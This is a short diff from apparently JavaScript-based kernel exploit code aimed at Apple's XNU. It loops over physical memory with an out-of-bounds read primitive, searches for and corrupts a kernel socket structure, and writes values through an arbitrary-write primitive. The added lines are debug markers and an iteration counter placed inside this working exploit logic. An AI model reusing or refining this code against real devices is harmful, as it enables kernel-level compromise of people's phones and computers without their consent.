@@ -1420,16 +1420,21 @@
       surface_mlock(search_mapping_address, search_mapping_size);
       uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n); // "SCN\0\0\0\0\0"
       let seeking_offset = 0n;
+      let iter_count = 0n;
       while (seeking_offset < search_mapping_size) {
+        uwrite64(_marker_surface + 0x3F30n, iter_count); // iteration counter
         kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
         uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n));
+        uwrite64(_marker_surface + 0x3F40n, 0x4641433000000000n); // "FAC0" — before find
         let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
+        uwrite64(_marker_surface + 0x3F40n, 0x4641433100000000n); // "FAC1" — after find
         uwrite64(_marker_surface + 0x3F68n, fac_result);
         if (fac_result == 0n) {
           success = true;
           break;
         }
         seeking_offset += PAGE_SIZE;
+        iter_count += 1n;
       }
       uwrite64(_marker_surface + 0x3F08n, 0x524c534500000000n); // "RLSE\0\0\0\0"
       // Skip sockets_release — mach_port_deallocate can hang after VFS race
